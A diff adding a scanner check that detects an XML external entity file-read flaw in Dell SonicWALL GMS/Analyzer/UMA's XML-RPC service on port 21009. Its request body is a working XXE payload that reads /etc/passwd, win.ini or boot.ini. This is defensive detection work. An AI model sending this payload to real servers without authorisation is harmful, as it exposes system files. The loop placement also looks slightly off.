@@ -1,0 +1,103 @@
+# Dell SonicWALL GMS / Analyzer / UMA 8.0 - 8.1 XML-RPC service (TCP 21009) XML external entity file read
+#
+# The XML-RPC service of the management suite resolves external entities in the posted request,
+# so a SYSTEM entity naming a local file puts its content into the parse error reply.
+#
+# Detection (QoD 75), on the XML-RPC port 21009 (the feed also runs on other web ports, where the
+# first request below filters it out):
+#   1. A harmless XML-RPC call (POST / with methodName noctis) must answer with an XML-RPC
+#      <methodResponse> (the service speaks XML-RPC).
+#   2. The request of the original check: a DOCTYPE declaring the entity noctis as
+#      file:///etc/passwd (then C:/windows/win.ini, C:/boot.ini), referenced in a value. The
+#      reply must hold the file's content: the "root:...:0:0:" line, the win.ini "; for 16-bit app
+#      support" header or the "[boot loader]" section, none of which the request itself contains.
+# Files are only read; nothing is written.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_sonicwall_universal_management_xxe_08_16.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.105873, GPL-2.0-only). Improvement over the NASL: it first checks that
+# the port speaks XML-RPC, and reads three files instead of one.
+uid: 88572754-8772-4649-904b-bebec1a29fc6
+name: "SonicWALL GMS / Analyzer / UMA XML-RPC XML external entity file read"
+description: |
+  The XML-RPC service (TCP 21009) of Dell SonicWALL GMS, Analyzer and UMA 8.0 and 8.1 resolves
+  external entities in the XML it receives, so an unauthenticated user can make it read local
+  files and return their content.
+
+  This check first requires an XML-RPC reply to a harmless call, then posts an XML-RPC request
+  with a DOCTYPE whose entity points at /etc/passwd (or the Windows win.ini / boot.ini) and
+  reports the vulnerability when the reply holds the file's content. Files are only read.
+cves: []
+severity: critical
+category: file-read
+confidence_base: 0.30
+tags: [sonicwall, gms, analyzer, uma, xxe, xml-rpc, file-read]
+services: [http, https]
+ports: [21009]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.sonicwall.com/support/product-notification/"
+  # OpenVAS/Greenbone NASL 2016/gb_sonicwall_universal_management_xxe_08_16.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-ping
+    action: set_var
+    var_name: ping
+    var_value: {status: 0, body: ""}
+
+  - id: ping
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/"
+    headers:
+      Content-Type: "text/xml"
+    body: '<?xml version="1.0" encoding="UTF-8"?><methodCall><methodName>noctis</methodName><params></params></methodCall>'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: ping
+
+  - id: init-xxe
+    action: set_var
+    var_name: xxe
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["etc/passwd", "C:/windows/win.ini", "C:/boot.ini"]
+      var: f
+
+  - id: read
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/"
+    condition: 'ping.status > 0 && type_of(ping.body) == "string" && stridx(ping.body, "<methodResponse") >= 0'
+    headers:
+      Content-Type: "text/xml"
+    body: '<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE noctis [<!ELEMENT noctis ANY ><!ENTITY noctis SYSTEM "file:///{{f}}">]><methodCall><methodName>noctis</methodName><params><param><value><struct><member><name>noctis</name><value><i4>&noctis;</i4></value></member></struct></value></param></params></methodCall>'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: xxe
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(xxe.body) == "string" { xxe.body } else { "" };
+      let m = eregmatch("(root:[^:\\s]*:0:0:[^\\r\\n]{0,40}|; for 16-bit app support|\\[boot loader\\])", b);
+      if xxe.status > 0 && m.len() > 1 { m[1] } else { "none" }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v
+    pattern: "^(root:|; for 16-bit|\\[boot loader)"
+    on_match:
+      finding:
+        title: "SonicWALL GMS / Analyzer / UMA XML-RPC XML external entity file read"
+        description: "The XML-RPC service resolved an external entity in the posted request and returned the content of the local file {{f}}, so an unauthenticated user can read files from the management server."
+        remediation: "Install the Dell SonicWALL hotfix for GMS / Analyzer / UMA 8.0 and 8.1 and restrict TCP port 21009 to trusted management hosts."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "XML-RPC request with an external entity for file:///{{f}} returned: {{v}}"
+      stop: true
